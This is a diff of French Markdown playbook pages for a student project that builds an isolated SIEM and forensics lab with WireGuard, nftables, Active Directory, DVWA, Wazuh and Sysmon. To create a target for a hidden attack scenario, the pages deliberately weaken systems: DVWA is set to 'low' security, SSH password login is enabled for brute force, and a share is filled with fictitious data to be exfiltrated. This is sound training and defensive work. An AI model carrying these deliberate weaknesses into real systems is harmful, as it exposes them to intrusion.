+- Une branche par étape ou groupe d'étapes : `<prenom>/<id>-<sujet>`.
+- Merge dans `main` **uniquement par Pull Request** relue par l'autre membre.
+- **Exception à l'aveugle** : Soufiane ne pousse rien qui révèle le scénario avant le tag `investigation-gelee` (voir [[PS-Scenario-attaque]]).
+
+## 4. Horodatage dans les notes
+
+Chaque constat écrit dans `investigation/` ou `forensique/` commence par l'heure UTC et la source :
+
+```text
+2026-12-15T14:03:22Z | Wazuh alerte 100103 | srv-web | connexion SSH réussie de 10.20.99.66 après 37 échecs
+```
+
+## 5. Ce qu'on ne commit jamais
+
+- Images disque et mémoire, fichiers `.vmdk`, `.vmem`, `.raw`, `.E01`, `.pcap` volumineux → stockés sur le disque preuves et la clé USB, **leur hash** va dans Git.
+- Clés privées WireGuard, mots de passe, `authd.pass`, fichier KeePassXC.
+- Webshell ou script malveillant récupéré : seulement son **hash** et un extrait **neutralisé** (`.txt`, lignes commentées) dans le rapport.
+- Le scénario d'attaque en clair avant le tag `investigation-gelee`.
+
+
+==================== ./02-Playbook/P0-Preparation.md ====================
+
+---
+titre: P0 — Préparation du labo
+tags: [siem, playbook, P0, infra]
+---
+
+# P0 — Préparation du labo (jalon J0)
+
+Objectif de la page : 7 VM créées, un réseau labo isolé qui fonctionne à travers les deux PC, l'Active Directory et DVWA en place, toutes les horloges en UTC, le dépôt Git prêt.
+
+Valeurs : [[Valeurs-de-reference]].
+
+---
+
+## P0-1 — Inventaire et prérequis
+
+**Responsable :** les deux · **Où :** PC hôtes
+
+1. VMware Workstation Pro (gratuit pour usage personnel depuis 2024) installé sur les deux PC, même version majeure ⚠ À VÉRIFIER.
+2. Télécharger les ISO (sur le PC qui héberge la VM) :
+
+| ISO | Qui | Source |
+|---|---|---|
+| Debian 12 netinst | Louki | debian.org |
+| Ubuntu Server 22.04 LTS | Louki + Soufiane | ubuntu.com |
+| Ubuntu 22.04 Desktop | Louki | ubuntu.com |
+| Windows Server 2022 évaluation | Soufiane | Microsoft Evaluation Center |
+| Windows 10 Enterprise LTSC 2021 évaluation | Soufiane | Microsoft Evaluation Center ⚠ À VÉRIFIER disponibilité |
+| Kali Linux (installateur) | Soufiane | kali.org |
+
+3. Noter l'empreinte SHA-256 de chaque ISO et la comparer à celle publiée par l'éditeur : c'est la première ligne de votre méthodologie d'intégrité.
+
+```powershell
+# [PC hôte Windows]
+Get-FileHash .\ubuntu-22.04.5-live-server-amd64.iso -Algorithm SHA256
+```
+```bash
+# [PC hôte macOS / Linux]
+shasum -a 256 ubuntu-22.04.5-live-server-amd64.iso
+```
+
+4. Créer le coffre **KeePassXC** `secucorp.kdbx` (mot de passe maître connu des deux), partagé hors Git (clé USB ou drive privé).
+
+> [!example] 📸 CAPTURE `P0-1-01` — Hash des ISO
+> **Quoi :** les SHA-256 calculés à côté de ceux publiés.
+> **Fichier :** `captures/P0/P0-1-01_hote_AAAAMMJJ_louki.png`
+> **Rapport :** §4 Méthodologie (intégrité dès la construction).
+
+---
+
+## P0-2 — Création des VM
+
+**Responsable :** chacun crée les VM de son PC · **Relecteur :** l'autre
+
+Créer les VM avec les tailles de [[Valeurs-de-reference#2. Machines virtuelles]]. Pour toutes :
+
+- disque **non découpé** en fichiers de 2 Go (« Store virtual disk as a single file ») : l'acquisition sera plus simple ;
+- **pas de chiffrement VMware**, pas de TPM ;
+- nom VMware = hostname (`srv-ad`, `pc-user`…).
+
+| VM | Cartes réseau VMware |
+|---|---|
+| `lab-gw` | 1 carte **Bridged** (elle reçoit le tunnel depuis la box) |
+| `siem`, `srv-web`, `srv-ad`, `pc-user`, `attacker` | 1 carte **NAT** (elle ne sert qu'à transporter le tunnel) |
+| `forensic` | 1 carte NAT pour installer les outils, **retirée** en fin de [[PC1-Acquisition-preuves#PC1-1 — Préparer la station forensique]] |
+
+Ajouter à `forensic` un **second disque** de 150 Go (disque des preuves).
+
+Pendant l'installation de chaque système : hostname exact, compte `louki` ou `soufiane`, mises à jour appliquées.
+
+> [!tip] 💾 COMMIT
+> **Branche :** `<prenom>/p0-vms` · **Fichiers :** `infra/vms.md` (tableau : VM, OS, version, vCPU, RAM, disque, date de création, hash de l'ISO)
+> **Message :** `feat(infra): inventaire des VM de <prenom>`
+
+---
+
+## P0-3 — Hub WireGuard et pare-feu sur `lab-gw`
+
+**Responsable :** Louki · **Relecteur :** Soufiane · **Où :** `lab-gw` en root
+
+### P0-3a — Paquets et routage
+
+```bash
+# [lab-gw] en tant que root
+apt update && apt install -y wireguard nftables chrony tcpdump curl
+echo 'net.ipv4.ip_forward=1' > /etc/sysctl.d/99-labgw.conf && sysctl --system
+timedatectl set-timezone UTC
+```
+
+### P0-3b — Clés
+
+Sur **chaque** peer (VM Linux, et via l'application WireGuard pour Windows), générer sa propre paire de clés. Sur `lab-gw` :
+
+```bash
+# [lab-gw] en tant que root
+umask 077; wg genkey | tee /etc/wireguard/hub.key | wg pubkey > /etc/wireguard/hub.pub
+cat /etc/wireguard/hub.pub   # → à copier dans infra/wireguard-public-keys.md
+```
+
+Clé privée → `<VAULT:wg-lab-gw>`.
+
+### P0-3c — Configuration du hub
+
+```ini
+# [lab-gw] /etc/wireguard/wg0.conf
+[Interface]
+Address = 10.20.0.1/24, 10.20.99.1/24
+ListenPort = 51820
+PrivateKey = <VAULT:wg-lab-gw>
+
+[Peer] # siem
+PublicKey = <clé publique de siem>
+AllowedIPs = 10.20.0.10/32
+[Peer] # srv-web
+PublicKey = <...>
+AllowedIPs = 10.20.0.20/32
+[Peer] # srv-ad
+PublicKey = <...>
+AllowedIPs = 10.20.0.30/32
+[Peer] # pc-user
+PublicKey = <...>
+AllowedIPs = 10.20.0.40/32
+[Peer] # attacker
+PublicKey = <...>
+AllowedIPs = 10.20.99.66/32
+[Peer] # louki-host
+PublicKey = <...>
+AllowedIPs = 10.20.0.201/32
+[Peer] # soufiane-host
+PublicKey = <...>
+AllowedIPs = 10.20.0.202/32
+```
+
+```bash
+systemctl enable --now wg-quick@wg0
+```
+
+### P0-3d — Pare-feu nftables
+
+```bash
+# [lab-gw] /etc/nftables.conf
+#!/usr/sbin/nft -f
+flush ruleset
+
+table inet labgw {
+  chain input {
+    type filter hook input priority 0; policy drop;
+    ct state established,related accept
+    iif lo accept
+    udp dport 51820 accept                                    # tunnel
+    iifname "wg0" ip saddr { 10.20.0.201, 10.20.0.202 } tcp dport 22 accept   # admin depuis les PC hôtes
+    iifname "wg0" ip saddr 10.20.0.0/24 udp dport 123 accept  # NTP (chrony)
+    iifname "wg0" icmp type echo-request accept
+    log prefix "LABGW-IN-DROP " level info drop
+  }
+
+  chain forward {
+    type filter hook forward priority 0; policy drop;
+    ct state established,related accept
+    # LAN SecuCorp ↔ LAN : réseau plat de PME
+    iifname "wg0" oifname "wg0" ip saddr 10.20.0.0/24 ip daddr 10.20.0.0/24 accept
+    # LAN → EXT : « Internet » simulé (l'exfiltration passera ici)
+    iifname "wg0" oifname "wg0" ip saddr 10.20.0.0/24 ip daddr 10.20.99.0/24 accept
+    # EXT → services publiés de SecuCorp
+    iifname "wg0" oifname "wg0" ip saddr 10.20.99.0/24 ip daddr 10.20.0.20 tcp dport { 22, 80 } accept
+    # --- FENÊTRE D'INSTALLATION (voir P0-4) : décommenter puis recommenter ---
+    # iifname "wg0" oifname "eth0" ip saddr 10.20.0.0/24 accept
+    log prefix "LABGW-FWD-DROP " level info drop
+  }
+}
+
+# --- FENÊTRE D'INSTALLATION (voir P0-4) ---
+# table ip nat {
+#   chain postrouting { type nat hook postrouting priority 100; oifname "eth0" masquerade }
+# }
+```
+
+```bash
+nft -c -f /etc/nftables.conf && systemctl enable --now nftables && nft list ruleset
+```
+
+> [!warning] Nom de l'interface physique
+> `eth0` est un exemple. Vérifier avec `ip -br a` (souvent `ens33`) et corriger le fichier **et cette page**.
+
+### P0-3e — Box de Louki
+
+- Réserver une IP locale fixe pour `lab-gw` (bail DHCP statique).
+- Rediriger **UDP 51820** de la box vers cette IP.
+- Si les deux PC ne sont pas sur le même réseau : créer `{{DDNS_HUB}}` (DuckDNS ou DDNS de la box).
+
+> [!example] 📸 CAPTURE `P0-3-01` — Hub prêt
+> **Quoi :** `hostname; date -u; wg show; nft list ruleset | head -40` sur `lab-gw`.
+> **Fichier :** `captures/P0/P0-3-01_lab-gw_AAAAMMJJ_louki.png`
+> **Rapport :** §3 Architecture.
+
+> [!tip] 💾 COMMIT
+> **Branche :** `louki/p0-hub` · **Fichiers :** `infra/lab-gw/nftables.conf`, `infra/lab-gw/wg0.conf.example` (clés remplacées par `<VAULT:...>`), `infra/wireguard-public-keys.md`
+> **Message :** `feat(infra): hub WireGuard et pare-feu du labo`
+
+---
+
+## P0-4 — Fenêtre d'installation et fermeture
+
+Les VM n'ont pas Internet une fois le tunnel monté. Pour installer Wazuh, Sysmon, DVWA, Zeek, on ouvre **une fenêtre tracée** :
+
+1. Décommenter les deux blocs « FENÊTRE D'INSTALLATION », `nft -f /etc/nftables.conf`.
+2. Écrire dans [[Journal-de-bord]] : `AAAA-MM-JJTHH:MMZ — fenêtre d'installation OUVERTE (louki)`.
+3. Installer ce qui est nécessaire (P0-7, P0-8, PA1, PA2).
+4. Recommenter, recharger, écrire `… FERMÉE`. **La fenêtre doit être fermée avant J3** et le reste jusqu'à la fin du projet.
+
+> [!example] 📸 CAPTURE `P0-4-01` — Fenêtre fermée
+> **Quoi :** `nft list ruleset` sans règle `masquerade` + `curl -m 5 https://example.com` qui échoue depuis `srv-web`.
+> **Fichier :** `captures/P0/P0-4-01_lab-gw_AAAAMMJJ_louki.png`
+> **Rapport :** §2 Contexte et périmètre (isolation).
+
+---
+
+## P0-5 — Peers WireGuard
+
+**Responsable :** chacun pour ses VM
+
+### Linux (`siem`, `srv-web`, `attacker`)
+
+```bash
+# [srv-web] en tant que root — adapter Address et la clé
+apt install -y wireguard
+umask 077; wg genkey | tee /etc/wireguard/wg.key | wg pubkey
+cat > /etc/wireguard/wg0.conf <<'EOF'
+[Interface]
+Address = 10.20.0.20/24
+PrivateKey = <VAULT:wg-srv-web>
+DNS = 10.20.0.30
+
+[Peer]
+PublicKey = <clé publique du hub>
+Endpoint = {{DDNS_HUB}}:51820
+AllowedIPs = 0.0.0.0/0
+PersistentKeepalive = 25
+EOF
+systemctl enable --now wg-quick@wg0
+```
+
+> [!warning] VM sur le même PC que le hub (`siem`)
+> Avec le nom DDNS, la box doit renvoyer le trafic vers elle-même (« NAT loopback »), ce que beaucoup de box refusent. Pour `siem`, mettre `Endpoint = <IP locale de lab-gw>:51820`.
+
+> [!note] `attacker` dans la zone EXT
+> Sur Kali : `Address = 10.20.99.66/24`, pas de ligne `DNS`.
+
+### Windows (`srv-ad`, `pc-user`)
+
+1. Installer le client WireGuard pour Windows (pendant la fenêtre, ou copier l'installeur sur la VM).
+2. « Ajouter un tunnel vide », nommer `secucorp`, coller la même structure (`Address = 10.20.0.30/24` ou `.40/24`, `DNS = 10.20.0.30`).
+3. Cocher **« Bloquer le trafic hors tunnel (kill-switch) »**.
+4. Lancer le tunnel comme **service** pour qu'il démarre avant l'ouverture de session :
+
+```powershell
+# [srv-ad] PowerShell administrateur
+& "C:\Program Files\WireGuard\wireguard.exe" /installtunnelservice "C:\ProgramData\WireGuard\secucorp.conf"
+```
+⚠ À VÉRIFIER : emplacement exact du fichier `.conf` exporté.
+
+### Vérification (depuis chaque VM)
+
+```bash
+ping -c 2 10.20.0.1 && ping -c 2 10.20.0.10
+curl -m 5 https://example.com || echo "OK : pas d'Internet"
+```
+
+---
+
+## P0-6 — UTC et NTP partout
+
+```bash
+# [toutes les VM Linux]
+timedatectl set-timezone UTC && timedatectl
+```
+```powershell
+# [srv-ad, pc-user]
+tzutil /s "UTC"
+# sur srv-ad uniquement, après la promotion (P0-7) : le PDC est la référence du domaine
+w32tm /config /manualpeerlist:"10.20.0.1" /syncfromflags:manual /reliable:yes /update
+```
+
+Sur `lab-gw`, chrony sert l'heure au labo (`allow 10.20.0.0/24` dans `/etc/chrony/chrony.conf`) et se cale sur l'horloge du PC hôte quand la fenêtre est fermée (`local stratum 8`). Les Linux pointent vers `10.20.0.1`.
+
+> [!example] 📸 CAPTURE `P0-6-01` — Horloges alignées
+> **Quoi :** `date -u` / `Get-Date -AsUTC` sur les 6 VM, prises à moins d'une minute d'écart (mosaïque).
+> **Fichier :** `captures/P0/P0-6-01_toutes_AAAAMMJJ_soufiane.png`
+> **Rapport :** §4 Méthodologie (fiabilité des horodatages).
+
+---
+
+## P0-7 — Active Directory et serveur de fichiers
+
+**Responsable :** Soufiane · **Relecteur :** Louki · **Où :** `srv-ad`, `pc-user`
+
+```powershell
+# [srv-ad] PowerShell administrateur — IP fixe dans le tunnel : 10.20.0.30
+Rename-Computer -NewName srv-ad -Restart
+Install-WindowsFeature AD-Domain-Services, DNS, FS-FileServer -IncludeManagementTools
+Install-ADDSForest -DomainName secucorp.local -DomainNetbiosName SECUCORP -InstallDns `
+  -SafeModeAdministratorPassword (Read-Host -AsSecureString "DSRM")   # → <VAULT:ad-dsrm>
+```
+
+Après redémarrage :
+
+```powershell
+# [srv-ad] structure et comptes fictifs
+New-ADOrganizationalUnit -Name "SecuCorp" -Path "DC=secucorp,DC=local"
+"Utilisateurs","Ordinateurs","Groupes","Services" | % { New-ADOrganizationalUnit -Name $_ -Path "OU=SecuCorp,DC=secucorp,DC=local" }
+$ou = "OU=Utilisateurs,OU=SecuCorp,DC=secucorp,DC=local"
+New-ADUser a.benali  -Name "Amina Benali"  -Path $ou -AccountPassword (Read-Host -AsSecureString) -Enabled $true
+New-ADUser k.idrissi -Name "Karim Idrissi" -Path $ou -AccountPassword (Read-Host -AsSecureString) -Enabled $true
+New-ADUser adm.soufiane -Name "Soufiane (admin)" -Path $ou -AccountPassword (Read-Host -AsSecureString) -Enabled $true
+New-ADUser svc-backup -Name "svc-backup" -Path "OU=Services,OU=SecuCorp,DC=secucorp,DC=local" -AccountPassword (Read-Host -AsSecureString) -Enabled $true
+Add-ADGroupMember "Domain Admins" adm.soufiane
+New-ADGroup GG-IT-Support -GroupScope Global -Path "OU=Groupes,OU=SecuCorp,DC=secucorp,DC=local"
+Add-ADGroupMember GG-IT-Support k.idrissi
+
+# Partage de fichiers avec des données FICTIVES (cible d'une éventuelle exfiltration)
+New-Item C:\Partage\RH, C:\Partage\Finance -ItemType Directory
+1..200 | % { "Employe$_;Fictif;$(Get-Random -Max 30000) MAD" } | Set-Content C:\Partage\RH\salaires_fictifs.csv
+New-SmbShare -Name Partage -Path C:\Partage -FullAccess "SECUCORP\Domain Admins" -ChangeAccess "SECUCORP\Domain Users"
+```
+
+Mots de passe → coffre KeePassXC (`<VAULT:ad-a.benali>`…). Leur robustesse fait partie de ce que Soufiane peut exploiter : **il les choisit seul** et Louki ne les consulte pas avant la révélation (entrée séparée dans le coffre, groupe « Rouge »).
+
+```powershell
+# [pc-user] — DNS = 10.20.0.30 dans le tunnel
+Rename-Computer -NewName pc-user -Restart
+Add-Computer -DomainName secucorp.local -OUPath "OU=Ordinateurs,OU=SecuCorp,DC=secucorp,DC=local" -Credential SECUCORP\adm.soufiane -Restart
+```
+
+Ouvrir une session `SECUCORP\a.benali` sur `pc-user` et y laisser quelques fichiers de travail fictifs (navigation, documents) : un poste « vivant » donne des artefacts réalistes.
+
+> [!example] 📸 CAPTURE `P0-7-01` — Domaine opérationnel
+> **Quoi :** « Utilisateurs et ordinateurs Active Directory » avec les OU, comptes et `pc-user` dans `Ordinateurs` ; `Get-SmbShare` sur `srv-ad`.
+> **Fichier :** `captures/P0/P0-7-01_srv-ad_AAAAMMJJ_soufiane.png`
+> **Rapport :** §2 Contexte et périmètre.
+
+> [!tip] 💾 COMMIT
+> **Branche :** `soufiane/p0-ad` · **Fichiers :** `infra/ad/creation-domaine.ps1` (mots de passe **lus au clavier**, jamais écrits)
+> **Message :** `feat(infra): domaine secucorp.local, OU, comptes fictifs, partage`
+
+---
+
+## P0-8 — DVWA sur `srv-web`
+
+**Responsable :** Soufiane · **Où :** `srv-web` (fenêtre d'installation ouverte)
+
+```bash
+# [srv-web] en tant que root
+apt install -y apache2 mariadb-server php php-mysqli php-gd libapache2-mod-php git auditd
+git clone https://github.com/digininja/DVWA.git /var/www/html/dvwa
+cp /var/www/html/dvwa/config/config.inc.php.dist /var/www/html/dvwa/config/config.inc.php
+mysql -e "CREATE DATABASE dvwa; CREATE USER 'dvwa'@'localhost' IDENTIFIED BY '<VAULT:dvwa-db>'; GRANT ALL ON dvwa.* TO 'dvwa'@'localhost';"
+sed -i "s/'p@ssw0rd'/'<mot de passe dvwa-db>'/; s/'impossible'/'low'/" /var/www/html/dvwa/config/config.inc.php
+chown -R www-data:www-data /var/www/html/dvwa/hackable/uploads
+systemctl restart apache2
+```
+
+⚠ À VÉRIFIER : noms exacts des variables dans `config.inc.php` (`db_password`, `default_security_level`) pour la version clonée.
+
+Puis depuis le navigateur de Soufiane (peer `soufiane-host`) : `http://10.20.0.20/dvwa/setup.php` → **Create / Reset Database**.
+
+Activer aussi SSH par mot de passe (cible possible de brute force) : `PasswordAuthentication yes` dans `/etc/ssh/sshd_config.d/50-lab.conf`, puis `systemctl restart ssh`. C'est une **faiblesse volontaire**, notée dans le registre (E-05).
+
+> [!example] 📸 CAPTURE `P0-8-01` — DVWA prêt
+> **Quoi :** page d'accueil DVWA, niveau de sécurité « low », URL visible.
+> **Fichier :** `captures/P0/P0-8-01_srv-web_AAAAMMJJ_soufiane.png`
+
+---
+
+## P0-9 — Dépôt Git
+
+**Responsable :** Louki · **Relecteur :** Soufiane
+
+Créer le dépôt **privé** `secucorp-siem-forensique` selon [[Depot-GitHub]] : arborescence, `.gitignore`, protection de `main`, modèles de PR.
+
+---
+
+## P0-10 — Test d'isolation et instantanés de référence
+
+```bash
+# [srv-web], [siem], [attacker] — et équivalent PowerShell sur Windows : Test-NetConnection example.com -Port 443
+curl -m 5 https://example.com; echo "code=$?"     # attendu : échec
+ping -c 2 10.20.0.30                               # attendu : OK (via le hub)
+```
+```bash
+# [lab-gw] la tentative doit apparaître dans le journal du pare-feu
+journalctl -k | grep LABGW-FWD-DROP | tail
+```
+
+Prendre un **instantané VMware** de chaque VM : `J0-reference`. Il servira de point de comparaison en forensique (fichiers ajoutés depuis l'état propre).
+
+> [!example] 📸 CAPTURE `P0-10-01` — Labo isolé
+> **Quoi :** échec `curl` sur une VM + ligne `LABGW-FWD-DROP` correspondante sur `lab-gw`, heures visibles.
+> **Fichier :** `captures/P0/P0-10-01_srv-web_lab-gw_AAAAMMJJ_louki.png`
+> **Rapport :** §2 Contexte et périmètre (règle d'or).
+
+**Jalon J0 atteint quand :** les 7 VM tournent, les pings passent par le hub, aucune VM n'atteint Internet, le domaine et DVWA répondent, et [[Registre-ecarts]] est envoyé à l'enseignant.
+
+
+==================== ./02-Playbook/PA1-Deploiement-SIEM.md ====================
+
+---
+titre: PA1 — Déploiement du SIEM Wazuh (A1)
+tags: [siem, playbook, PA1, wazuh]
+---
+
+# PA1 — Déploiement du SIEM (partie A1, jalon J1)
+
+**Responsable :** Louki · **Relecteur :** Soufiane (agents Windows et `srv-web` installés par Soufiane)
+**Prérequis :** [[P0-Preparation]] terminé, fenêtre d'installation **ouverte** ([[P0-Preparation#P0-4 — Fenêtre d'installation et fermeture]]).
+
+---
+
+## PA1-1 — Installation tout-en-un
+
+```bash
+# [siem] en tant que louki (sudo)
+sudo hostnamectl set-hostname siem && sudo timedatectl set-timezone UTC
+curl -sO https://packages.wazuh.com/4.x/wazuh-install.sh     # ⚠ À VÉRIFIER : remplacer 4.x par la version de la page Quickstart
+sudo bash ./wazuh-install.sh -a 2>&1 | tee ~/wazuh-install.log
+```
+
+L'installeur affiche à la fin l'utilisateur `admin` et son mot de passe : le copier immédiatement dans `<VAULT:wazuh-admin>`. Tous les mots de passe générés sont aussi dans `wazuh-install-files.tar` :
+
+```bash
+sudo tar -O -xvf wazuh-install-files.tar wazuh-install-files/wazuh-passwords.txt
+# → copier dans KeePassXC, puis supprimer le fichier tar de la VM
+```
+
+> [!warning] 6 Go de RAM
+> Si l'indexer ne démarre pas (`systemctl status wazuh-indexer`), réduire sa mémoire Java : `-Xms2g -Xmx2g` dans `/etc/wazuh-indexer/jvm.options`, puis `systemctl restart wazuh-indexer`.
+
+**Vérification :**
+
+```bash
+sudo systemctl is-active wazuh-manager wazuh-indexer wazuh-dashboard filebeat
+```
+Attendu : quatre fois `active`. Puis ouvrir `https://10.20.0.10` depuis le PC de Louki (peer `louki-host`) et se connecter.
+
+> [!example] 📸 CAPTURE `PA1-1-01` — Services Wazuh actifs
+> **Quoi :** commande ci-dessus + `date -u`, invite `louki@siem`.
+> **Fichier :** `captures/PA1/PA1-1-01_siem_AAAAMMJJ_louki.png`
+> **Rapport :** §3 Architecture du SIEM.
+
+---
+
+## PA1-2 — Sécuriser le SIEM
+
+### Mot de passe de l'interface
+
+```bash
+sudo /usr/share/wazuh-indexer/plugins/opensearch-security/tools/wazuh-passwords-tool.sh -u admin -p '<VAULT:wazuh-admin>'
+```
+
+### Enrôlement des agents protégé
+
+```bash
+echo '<VAULT:wazuh-authd>' | sudo tee /var/ossec/etc/authd.pass >/dev/null
+sudo chmod 640 /var/ossec/etc/authd.pass && sudo chown root:wazuh /var/ossec/etc/authd.pass
+```
+
+Dans `/var/ossec/etc/ossec.conf`, section `<auth>` :
+
+```xml
+<auth>
+  <use_password>yes</use_password>
+  ...
+</auth>
+```
+
+```bash
+sudo systemctl restart wazuh-manager
+```
+
+---
+
+## PA1-3 — Archivage de tous les événements
+
+Sans archivage, seules les **alertes** sont cherchables. Pour pivoter en partie B, il faut aussi les événements « normaux ».
+
+```xml
+<!-- [siem] /var/ossec/etc/ossec.conf, section <global> -->
+<logall_json>yes</logall_json>
+```
+
+```yaml
+# [siem] /etc/filebeat/filebeat.yml, module wazuh
+filebeat.modules:
+  - module: wazuh
+    alerts:
+      enabled: true
+    archives:
+      enabled: true      # était false
+```
+
+```bash
+sudo systemctl restart wazuh-manager filebeat
+```
+
+Dans l'interface : **Dashboards Management → Index patterns → Create** → `wazuh-archives-*`, champ de temps `timestamp` ⚠ À VÉRIFIER (menu selon la version).
+
+> [!example] 📸 CAPTURE `PA1-3-01` — Index des archives
+> **Quoi :** l'index pattern `wazuh-archives-*` et quelques événements dans *Discover*.
+> **Fichier :** `captures/PA1/PA1-3-01_siem_AAAAMMJJ_louki.png`
+> **Rapport :** §3 et §4 (pourquoi l'archivage est indispensable à l'investigation).
+
+---
+
+## PA1-4 — Groupes d'agents
+
+```bash
+# [siem]
+for g in windows dc linux-web network; do sudo /var/ossec/bin/agent_groups -a -g $g -q; done
+sudo /var/ossec/bin/agent_groups -l
+```
+
+Les fichiers `agent.conf` de chaque groupe (dans `/var/ossec/etc/shared/<groupe>/`) sont remplis en [[PA2-Collecte-logs]].
+
+---
+
+## PA1-5 — Installer les agents
+
+### Linux : `srv-web` (Soufiane) et `lab-gw` (Louki)
+
+```bash
+# [srv-web] en tant que root — sur lab-gw, remplacer le groupe par "network" et le nom par lab-gw
+curl -s https://packages.wazuh.com/key/GPG-KEY-WAZUH | gpg --no-default-keyring --keyring gnupg-ring:/usr/share/keyrings/wazuh.gpg --import
+chmod 644 /usr/share/keyrings/wazuh.gpg
+echo "deb [signed-by=/usr/share/keyrings/wazuh.gpg] https://packages.wazuh.com/4.x/apt/ stable main" > /etc/apt/sources.list.d/wazuh.list
+apt update
+WAZUH_MANAGER="10.20.0.10" WAZUH_AGENT_NAME="srv-web" WAZUH_AGENT_GROUP="linux-web" \
+WAZUH_REGISTRATION_PASSWORD='<VAULT:wazuh-authd>' apt install -y wazuh-agent
+systemctl daemon-reload && systemctl enable --now wazuh-agent
+```
+
+> [!warning] Versions
+> La version de l'agent doit être **inférieure ou égale** à celle du manager. Si `apt` installe une version plus récente : `apt install wazuh-agent=<version>-1`.
+
+### Windows : `srv-ad` et `pc-user` (Soufiane)
+
+Télécharger l'installeur MSI (pendant la fenêtre) depuis la page de l'agent Windows de la documentation Wazuh, puis :
+
+```powershell
+# [srv-ad] PowerShell administrateur — sur pc-user : nom pc-user, groupe "windows"
+msiexec.exe /i wazuh-agent-4.x.x-1.msi /q WAZUH_MANAGER="10.20.0.10" WAZUH_AGENT_NAME="srv-ad" `
+  WAZUH_AGENT_GROUP="windows,dc" WAZUH_REGISTRATION_PASSWORD="<VAULT:wazuh-authd>"
+NET START WazuhSvc
+```
+
+> [!tip] Plus simple
+> Dans l'interface Wazuh, **Agents → Deploy new agent** génère la commande exacte pour chaque système. Vérifier qu'elle contient bien le groupe et le mot de passe d'enrôlement.
+
+---
+
+## PA1-6 — Vérification
+
+```bash
+# [siem]
+sudo /var/ossec/bin/agent_control -l
+```
+Attendu : `srv-web`, `srv-ad`, `pc-user`, `lab-gw` en `Active`.
+
+> [!example] 📸 CAPTURE `PA1-6-01` — Agents actifs
+> **Quoi :** page **Agents** de l'interface : 4 agents actifs, groupes, versions, IP `10.20.0.x`.
+> **Fichier :** `captures/PA1/PA1-6-01_siem_AAAAMMJJ_louki.png`
+> **Rapport :** §3 Architecture du SIEM (et annexe L2).
+
+> [!tip] 💾 COMMIT
+> **Branche :** `louki/pa1-wazuh` · **Fichiers :** `siem/wazuh/manager/ossec.conf` (sans secret), `siem/wazuh/manager/filebeat-extrait.yml`, `siem/install/installation.md` (version installée, date, durée, problèmes rencontrés)
+> **Message :** `feat(siem): Wazuh tout-en-un, archivage, groupes d'agents`
+
+**Jalon J1 atteint quand :** les 4 agents sont actifs et les événements de chacun apparaissent dans `wazuh-archives-*`.
+
+
+==================== ./02-Playbook/PA2-Collecte-logs.md ====================
+
+---
+titre: PA2 — Collecte et centralisation des logs (A2)
+tags: [siem, playbook, PA2, collecte, sysmon]
+---
+
+# PA2 — Collecte et centralisation des logs (partie A2, jalon J2)
+
+**Responsables :** Soufiane (Windows, AD, `srv-web`), Louki (configuration centralisée, `lab-gw`, validation) · **Relecteur :** l'autre
+**Prérequis :** [[PA1-Deploiement-SIEM]] terminé, fenêtre d'installation ouverte.
+
+Matrice cible : [[Dossier-architecture#7. Matrice des sources de logs (A2)]].
+
+---
+
+## PA2-1 — Sysmon sur `srv-ad` et `pc-user`
+
+**Responsable :** Soufiane
+
+1. Télécharger Sysmon (Sysinternals) et `sysmonconfig.xml` du projet **sysmon-modular** (Olaf Hartong, GitHub, fichier à la racine).
+2. Noter le SHA-256 des deux fichiers dans `siem/sysmon/README.md`.
+
+```powershell
+# [srv-ad] puis [pc-user], PowerShell administrateur
+.\Sysmon64.exe -accepteula -i .\sysmonconfig.xml
+Get-Service Sysmon64
+Get-WinEvent -LogName "Microsoft-Windows-Sysmon/Operational" -MaxEvents 5 | Format-Table TimeCreated, Id, Message -Wrap
+```
+
+> [!tip] 💾 COMMIT
+> **Branche :** `soufiane/pa2-sysmon` · **Fichiers :** `siem/sysmon/sysmonconfig.xml`, `siem/sysmon/README.md` (source, version, hash)
+> **Message :** `feat(collecte): Sysmon avec la configuration sysmon-modular`
+
+---
+
+## PA2-2 — Stratégie d'audit du domaine (GPO)
+
+**Responsable :** Soufiane · **Où :** `srv-ad`, console *Gestion des stratégies de groupe*
+
+Créer la GPO **`SecuCorp-Audit`**, liée à la racine du domaine `secucorp.local` (elle s'applique donc au DC et à `pc-user`).
+
+### Audit avancé
+
+`Configuration ordinateur → Stratégies → Paramètres Windows → Paramètres de sécurité → Configuration avancée de la stratégie d'audit`
+
+| Catégorie | Sous-catégorie | Valeur | Événements obtenus |
+|---|---|---|---|
+| Connexion de compte | Validation des informations d'identification | Succès, Échec | 4776 |
+| Connexion de compte | Service d'authentification Kerberos | Succès, Échec | 4768, 4771 |
+| Connexion de compte | Opérations de ticket du service Kerberos | Succès, Échec | 4769 |
+| Gestion des comptes | Gestion des comptes d'utilisateur | Succès, Échec | 4720, 4722, 4724, 4738 |
+| Gestion des comptes | Gestion des groupes de sécurité | Succès | 4728, 4732, 4756 |
+| Suivi détaillé | Création du processus | Succès | 4688 |
+| Ouverture/fermeture de session | Ouvrir la session | Succès, Échec | 4624, 4625 |
+| Ouverture/fermeture de session | Ouverture de session spéciale | Succès | 4672 |
+| Accès aux objets | Autres événements d'accès à l'objet | Succès, Échec | 4698 (tâche planifiée créée) |
+| Accès aux objets | Partage de fichiers | Succès, Échec | 5140 |
+| Changement de stratégie | Modification de la stratégie d'audit | Succès | 4719 |
+| Système | Extension système de sécurité | Succès | 4697 (service installé) |
+| Accès DS | Modifications du service d'annuaire | Succès | 5136 |
+
+Et : `Options de sécurité → Audit : force les paramètres de sous-catégorie…` = **Activé**.
+
+### Ligne de commande dans 4688 et journalisation PowerShell
+
+| Chemin (Modèles d'administration) | Paramètre | Valeur |
+|---|---|---|
+| Système → Audit de création de processus | Inclure la ligne de commande dans les événements de création de processus | Activé |
+| Composants Windows → Windows PowerShell | Activer la journalisation des blocs de scripts PowerShell | Activé |
+| Composants Windows → Windows PowerShell | Activer la journalisation des modules | Activé, modules `*` |
+
+### Taille des journaux
+
+`Paramètres Windows → Paramètres de sécurité → Journal des événements` : journal Sécurité **512 Mo**, Système 128 Mo, rétention « remplacer si nécessaire ». Les canaux Sysmon et PowerShell/Operational se règlent avec `wevtutil sl "Microsoft-Windows-Sysmon/Operational" /ms:268435456` (256 Mo) sur chaque machine.
+
+### Vérification
+
+```powershell
+# [pc-user] puis [srv-ad]
+gpupdate /force
+auditpol /get /category:* | findstr /i "Process Kerberos Credential Logon Group Other"
+```
+
+> [!example] 📸 CAPTURE `PA2-2-01` — Audit appliqué
+> **Quoi :** sortie `auditpol` sur `pc-user` + GPO `SecuCorp-Audit` dans la console.
